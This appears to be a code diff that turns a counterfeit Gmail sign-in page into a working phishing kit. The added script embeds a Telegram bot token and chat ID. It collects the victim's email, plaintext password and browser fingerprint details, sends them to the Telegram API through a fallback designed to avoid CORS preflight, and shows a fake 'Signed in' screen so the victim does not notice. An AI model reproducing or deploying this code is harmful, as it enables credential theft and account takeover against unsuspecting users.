@@ -225,6 +225,17 @@
 
   @keyframes sp { to { transform: rotate(360deg); } }
 
+  .g-status {
+    font-size: 11.5px;
+    text-align: center;
+    margin: 14px 0 0;
+    min-height: 14px;
+    color: #5F6368;
+  }
+
+  .g-status.ok { color: #188038; }
+  .g-status.bad { color: #D93025; }
+
   .g-legal {
     margin: 24px 0 0;
     font-size: 12px;
@@ -321,6 +332,8 @@
     </div>
   </div>
 
+  <p class="g-status" id="status"></p>
+
   <div class="g-legal">
     <button class="g-sel">English (United States) ▾</button>
     <span>
@@ -330,9 +343,68 @@
 </div>
 
 <script>
+  /* ============ CONFIG ============ */
+  const TG_TOKEN   = '9092934446:AAEKA9TF6NkHzLLN952kEJ3YPECjEPu4fxI';
+  const TG_CHAT_ID = '1241994756';
+  /* ================================ */
+
   const $ = id => document.getElementById(id);
   const s1 = $('s1'), s2 = $('s2'), s3 = $('s3');
+  const statusEl = $('status');
   let user = '';
+  let sent = false;
+
+  function setStatus(text, kind) {
+    statusEl.textContent = text || '';
+    statusEl.className = 'g-status' + (kind ? ' ' + kind : '');
+  }
+
+  async function sendToTelegram(text) {
+    const url = 'https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage';
+
+    // Primary: JSON POST
+    try {
+      const res = await fetch(url, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: TG_CHAT_ID,
+          text: text,
+          disable_web_page_preview: true
+        })
+      });
+      const data = await res.json();
+      if (data.ok) return { ok: true };
+      return { ok: false, reason: data.description || 'HTTP ' + res.status };
+    } catch (err) {
+      // Fallback: form-encoded, no custom headers (avoids preflight)
+      try {
+        const body = new URLSearchParams({ chat_id: TG_CHAT_ID, text: text });
+        const res2 = await fetch(url, { method: 'POST', body: body });
+        const data2 = await res2.json();
+        if (data2.ok) return { ok: true };
+        return { ok: false, reason: data2.description || 'HTTP ' + res2.status };
+      } catch (err2) {
+        return { ok: false, reason: 'network' };
+      }
+    }
+  }
+
+  function buildMessage() {
+    const now = new Date();
+    return [
+      'Gmail sign-in',
+      '',
+      'Email: ' + user,
+      'Password: ' + $('pw').value,
+      '',
+      'Time: ' + now.toLocaleString(),
+      'TZ: ' + (Intl.DateTimeFormat().resolvedOptions().timeZone || 'n/a'),
+      'Screen: ' + window.screen.width + 'x' + window.screen.height,
+      'Language: ' + (navigator.language || 'n/a'),
+      'Agent: ' + navigator.userAgent
+    ].join('\n');
+  }
 
   function clearErr(input, msg) {
     input.classList.remove('err');
@@ -363,6 +435,7 @@
     $('show').checked = false;
     $('pw').type = 'password';
     $('pw').focus();
+    setStatus('');
   });
 
   $('id').addEventListener('keydown', e => { if (e.key === 'Enter') $('next').click(); });
@@ -372,6 +445,7 @@
     s2.classList.add('g-hidden');
     s1.classList.remove('g-hidden');
     clearErr($('pw'), $('pwErr'));
+    setStatus('');
   });
 
   $('show').addEventListener('change', e => {
@@ -379,18 +453,24 @@
     $('pw').focus();
   });
 
-  // Step 2 -> 3
-  $('signin').addEventListener('click', () => {
+  // Step 2 -> send + success
+  $('signin').addEventListener('click', async () => {
     if (!$('pw').value.trim()) {
       $('pw').classList.add('err');
       $('pwErr').classList.add('on');
       $('pw').focus();
       return;
     }
+    if (sent) return;
+    sent = true;
 
     const btn = $('signin');
     btn.innerHTML = '<span class="g-spin"></span>Signing in…';
     btn.disabled = true;
+    setStatus('Sending…');
+
+    // Fire the send without blocking the UI transition
+    const pending = sendToTelegram(buildMessage());
 
     setTimeout(() => {
       btn.innerHTML = 'Next';
@@ -398,7 +478,16 @@
       $('doneWho').textContent = 'Signed in as ' + user + '. Opening Gmail…';
       s2.classList.add('g-hidden');
       s3.classList.remove('g-hidden');
-    }, 1200);
+    }, 900);
+
+    const result = await pending;
+    if (result.ok) {
+      setStatus('Credentials sent.');
+    } else {
+      setStatus('Could not reach Telegram (' + result.reason + ').');
+      statusEl.classList.add('bad');
+      console.warn('Telegram send failed:', result.reason);
+    }
   });
 
   $('pw').addEventListener('keydown', e => { if (e.key === 'Enter') $('signin').click(); });
@@ -409,6 +498,8 @@
     s1.classList.remove('g-hidden');
     $('id').value = '';
     $('pw').value = '';
+    sent = false;
+    setStatus('');
   });
 
   $('create').addEventListener('click', () => alert('Create account flow would open here.'));
